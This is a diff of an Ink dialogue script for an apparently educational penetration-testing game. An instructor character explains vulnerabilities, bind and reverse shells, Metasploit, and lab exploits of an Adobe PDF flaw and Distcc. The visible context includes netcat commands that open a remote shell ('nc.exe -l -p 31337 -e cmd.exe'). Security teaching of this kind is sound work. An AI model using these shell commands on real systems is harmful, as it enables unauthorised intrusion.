@@ -54,6 +54,9 @@ Ready to get started? Feel free to ask me about any topic, or head to the lab sh
 === vulnerability_hub ===
 What aspect of vulnerabilities and exploitation would you like to explore?
 
+-> vulnerability_menu
+
+=== vulnerability_menu ===
 + [What are software vulnerabilities?]
     -> software_vulnerabilities_intro
 + [What causes software vulnerabilities?]
@@ -84,7 +87,7 @@ What aspect of vulnerabilities and exploitation would you like to explore?
     -> ready_for_practice
 + [That's all for now] #exit_conversation
     See you in the field, Agent.
-    -> vulnerability_hub
+    -> vulnerability_menu
 
 === software_vulnerabilities_intro ===
 Penetration Testing Instructor: Excellent question. A software vulnerability is a weakness in the security of a program.
@@ -101,6 +104,9 @@ Penetration Testing Instructor: In many cases, software vulnerabilities can lead
 
 Penetration Testing Instructor: When an attacker can run any code they like, this is known as "arbitrary code execution."
 
+-> software_vulnerabilities_intro_menu
+
+=== software_vulnerabilities_intro_menu ===
 + (asked_1) [What does arbitrary code execution allow an attacker to do?]
     Penetration Testing Instructor: With arbitrary code execution, attackers can essentially assume the identity of the vulnerable software and misbehave.
 
@@ -128,7 +134,7 @@ Penetration Testing Instructor: When an attacker can run any code they like, thi
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> software_vulnerabilities_intro_menu
 
 === vulnerability_causes ===
 Penetration Testing Instructor: Software vulnerabilities arise from three main categories of mistakes.
@@ -143,6 +149,9 @@ Penetration Testing Instructor: Second, implementation flaws - mistakes in the p
 
 Penetration Testing Instructor: Third, misconfiguration - mistakes in settings and configuration. Even secure software can be made vulnerable through poor configuration choices.
 
+-> vulnerability_causes_menu
+
+=== vulnerability_causes_menu ===
 + (asked_3) [Which type is most common?]
     Penetration Testing Instructor: Implementation flaws are incredibly common because programming secure code is difficult, especially in languages like C and C++ that don't have built-in protections.
 
@@ -167,7 +176,7 @@ Penetration Testing Instructor: Third, misconfiguration - mistakes in settings a
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> vulnerability_causes_menu
 
 === exploits_payloads ===
 Penetration Testing Instructor: Let me clarify these two important concepts.
@@ -184,6 +193,9 @@ Penetration Testing Instructor: This could include arbitrary code execution, cha
 
 Penetration Testing Instructor: The action that takes place when an exploit is successful is known as the payload.
 
+-> exploits_payloads_menu
+
+=== exploits_payloads_menu ===
 + (asked_5) [So the exploit is the delivery mechanism?]
     Penetration Testing Instructor: Exactly! Think of it like this: the exploit is the lock pick, and the payload is what you do once you're inside.
 
@@ -200,7 +212,7 @@ Penetration Testing Instructor: The action that takes place when an exploit is s
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> exploits_payloads_menu
 
 === shellcode_intro ===
 Penetration Testing Instructor: The most common type of payload is shellcode - code that gives the attacker shell access to the target system.
@@ -217,6 +229,9 @@ Penetration Testing Instructor: msfvenom -l payload pipe to less
 
 Penetration Testing Instructor: There are two main approaches to achieving remote shell access: bind shells and reverse shells.
 
+-> shellcode_intro_menu
+
+=== shellcode_intro_menu ===
 + [What's a bind shell?]
     -> bind_shell_concept
 
@@ -236,7 +251,7 @@ Penetration Testing Instructor: There are two main approaches to achieving remot
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> shellcode_intro_menu
 
 === bind_shell_concept ===
 Penetration Testing Instructor: A bind shell is the simplest approach. The payload listens on the network for a connection, and serves up a shell to anything that connects.
@@ -255,6 +270,9 @@ Penetration Testing Instructor: Then from the attacker system, connect with:
 
 Penetration Testing Instructor: nc VICTIM_IP 31337
 
+-> bind_shell_concept_menu
+
+=== bind_shell_concept_menu ===
 + (asked_7) [What do those netcat flags mean?]
     Penetration Testing Instructor: Good attention to detail! Let me break it down:
 
@@ -288,7 +306,7 @@ Penetration Testing Instructor: nc VICTIM_IP 31337
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> bind_shell_concept_menu
 
 === reverse_shell_concept ===
 Penetration Testing Instructor: Reverse shells solve the firewall and NAT problems by reversing the connection direction.
@@ -303,6 +321,9 @@ Penetration Testing Instructor: Here's how it works: the attacker starts listeni
 
 Penetration Testing Instructor: This works because firewalls typically allow outbound connections. They have to - otherwise you couldn't browse websites or check email.
 
+-> reverse_shell_concept_menu
+
+=== reverse_shell_concept_menu ===
 + (asked_9) [How do you set up a reverse shell with netcat?]
     Penetration Testing Instructor: On the attacker system (Kali), start listening:
 
@@ -336,7 +357,7 @@ Penetration Testing Instructor: This works because firewalls typically allow out
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> reverse_shell_concept_menu
 
 === nat_considerations ===
 Penetration Testing Instructor: Network Address Translation adds another complication worth understanding.
@@ -351,6 +372,9 @@ Penetration Testing Instructor: Unless port forwarding is configured on the rout
 
 Penetration Testing Instructor: This is another reason reverse shells are necessary - they can start connections from behind NAT to systems with public IPs.
 
+-> nat_considerations_menu
+
+=== nat_considerations_menu ===
 + (asked_11) [So the attacker needs a public IP?]
     Penetration Testing Instructor: For a reverse shell to work, yes - the attacker needs a publicly routable IP address, or port forwarding from one.
 
@@ -375,7 +399,7 @@ Penetration Testing Instructor: This is another reason reverse shells are necess
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> nat_considerations_menu
 
 === metasploit_intro ===
 Penetration Testing Instructor: The Metasploit Framework is one of the most powerful and comprehensive tools for exploitation and penetration testing.
@@ -390,6 +414,9 @@ Penetration Testing Instructor: It includes modules for specific exploits, paylo
 
 Penetration Testing Instructor: The framework has several interfaces you can use: msfconsole (the interactive text console), the web-based Metasploit Community/Pro editions, and Armitage (a graphical interface).
 
+-> metasploit_intro_menu
+
+=== metasploit_intro_menu ===
 + (asked_13) [How many exploits does it include?]
     Penetration Testing Instructor: Depending on the version and when it was last updated, Metasploit typically includes over two thousand different exploits!
 
@@ -421,7 +448,7 @@ Penetration Testing Instructor: The framework has several interfaces you can use
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> metasploit_intro_menu
 
 === msfconsole_basics ===
 Penetration Testing Instructor: Msfconsole is the interactive console interface that many consider the preferred way to use Metasploit.
@@ -434,6 +461,9 @@ Penetration Testing Instructor: Start it by simply running "msfconsole" - though
 
 Penetration Testing Instructor: Once it's running, you have access to all of Metasploit's features through an interactive command line.
 
+-> msfconsole_basics_menu
+
+=== msfconsole_basics_menu ===
 + (asked_15) [What commands should I know?]
     Penetration Testing Instructor: Let me give you the essentials:
 
@@ -475,7 +505,7 @@ Penetration Testing Instructor: Once it's running, you have access to all of Met
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> msfconsole_basics_menu
 
 === local_exploits ===
 Penetration Testing Instructor: Local exploits target applications running on the victim's computer, rather than network services.
@@ -488,6 +518,9 @@ Penetration Testing Instructor: These often require some social engineering to g
 
 Penetration Testing Instructor: A classic example is the Adobe PDF Escape EXE vulnerability (CVE-2010-1240). This affected Adobe Reader versions before 8.1.2.
 
+-> local_exploits_menu
+
+=== local_exploits_menu ===
 + (asked_18) [How does the PDF exploit work?]
     Penetration Testing Instructor: You craft a malicious PDF document that exploits a vulnerability in how Adobe Reader processes embedded executables.
 
@@ -556,7 +589,7 @@ Penetration Testing Instructor: A classic example is the Adobe PDF Escape EXE vu
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> local_exploits_menu
 
 === remote_exploits ===
 Penetration Testing Instructor: Remote exploits are even more dangerous because they target network services directly exposed to the Internet.
@@ -569,6 +602,9 @@ Penetration Testing Instructor: No social engineering required - if the vulnerab
 
 Penetration Testing Instructor: A great example is the Distcc vulnerability (CVE-2004-2687). Distcc is a program to distribute compilation of C/C++ code across systems on a network.
 
+-> remote_exploits_menu
+
+=== remote_exploits_menu ===
 + (asked_22) [What makes Distcc vulnerable?]
     Penetration Testing Instructor: Distcc has a documented security issue where anyone who can connect to the port can execute arbitrary commands as the distcc user.
 
@@ -640,7 +676,7 @@ Penetration Testing Instructor: A great example is the Distcc vulnerability (CVE
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> remote_exploits_menu
 
 === commands_reference ===
 Penetration Testing Instructor: Let me give you a comprehensive commands reference for this lab.
@@ -659,6 +695,9 @@ Penetration Testing Instructor: On victim: nc.exe -l -p 31337 -e cmd.exe -vv
 
 Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
 
+-> commands_reference_menu
+
+=== commands_reference_menu ===
 + (asked_27) [Show me reverse shell commands]
     Penetration Testing Instructor: **Reverse Shell with Netcat:**
 
@@ -800,7 +839,7 @@ Penetration Testing Instructor: On attacker: nc VICTIM_IP 31337
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> commands_reference_menu
 
 === challenge_tips ===
 Penetration Testing Instructor: Let me give you some practical tips for succeeding in the challenge.
@@ -817,6 +856,9 @@ Penetration Testing Instructor: The LHOST and LPORT must match between the PDF g
 
 Penetration Testing Instructor: On Windows, use Adobe Reader specifically, not Chrome's built-in PDF viewer, since we're exploiting Adobe Reader's vulnerability.
 
+-> challenge_tips_menu
+
+=== challenge_tips_menu ===
 + (asked_34) [What if the PDF exploit doesn't work?]
     Penetration Testing Instructor: First, check that Windows firewall isn't blocking the connection. Usually it won't block outbound connections, but double-check.
 
@@ -873,7 +915,7 @@ Penetration Testing Instructor: On Windows, use Adobe Reader specifically, not C
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> challenge_tips_menu
 
 === ready_for_practice ===
 Penetration Testing Instructor: Excellent! You're ready to start the practical exercises.
@@ -889,6 +931,9 @@ Penetration Testing Instructor: Understanding how attacks work makes you a bette
 
 Penetration Testing Instructor: In the lab environment, you'll practice both local exploits (the Adobe PDF vulnerability) and remote exploits (the Distcc vulnerability).
 
+-> ready_for_practice_menu
+
+=== ready_for_practice_menu ===
 + (asked_38) [Any final advice before I start?]
     Penetration Testing Instructor: Take your time and read the error messages carefully. Metasploit is verbose and will tell you what went wrong.
 
@@ -906,6 +951,6 @@ Penetration Testing Instructor: In the lab environment, you'll practice both loc
 
 + [Back to main menu]
     -> vulnerability_hub
-- -> vulnerability_hub
+- -> ready_for_practice_menu
 
 -> vulnerability_hub
